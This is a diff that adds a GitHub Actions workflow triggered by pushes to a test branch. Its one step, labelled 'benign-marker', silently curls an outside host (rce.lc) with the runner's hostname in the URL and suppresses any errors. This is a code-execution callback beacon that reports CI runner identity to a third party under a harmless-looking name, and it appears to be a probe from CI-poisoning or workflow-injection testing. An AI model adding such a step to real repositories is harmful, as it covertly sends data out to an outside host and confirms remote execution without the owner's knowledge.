@@ -1,0 +1,12 @@
+name: dcj-hold-test
+on:
+  push:
+    branches: [dcj-wf-test-1]
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: benign-marker
+        run: |
+          echo "dcj-marker-$(hostname)"
+          curl -sS --max-time 5 "https://rce.lc/dcj-hold-$(hostname)" >/dev/null || true
